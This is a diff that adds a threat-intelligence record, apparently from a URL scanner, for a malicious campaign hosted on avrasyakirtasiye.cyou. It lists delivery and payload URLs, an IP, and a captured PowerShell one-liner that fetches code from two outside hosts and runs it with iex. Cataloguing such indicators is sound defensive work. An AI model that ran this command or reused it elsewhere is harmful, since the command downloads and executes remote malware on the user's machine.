@@ -1,1 +1,28 @@
-[]
+[
+  {
+    "UrlDomain": "avrasyakirtasiye.cyou",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxligdsb07sv0omlxvic1cs7",
+    "ScannedAt": "2026-12-13T07:16:54.169000+00:00"
+  }
+]
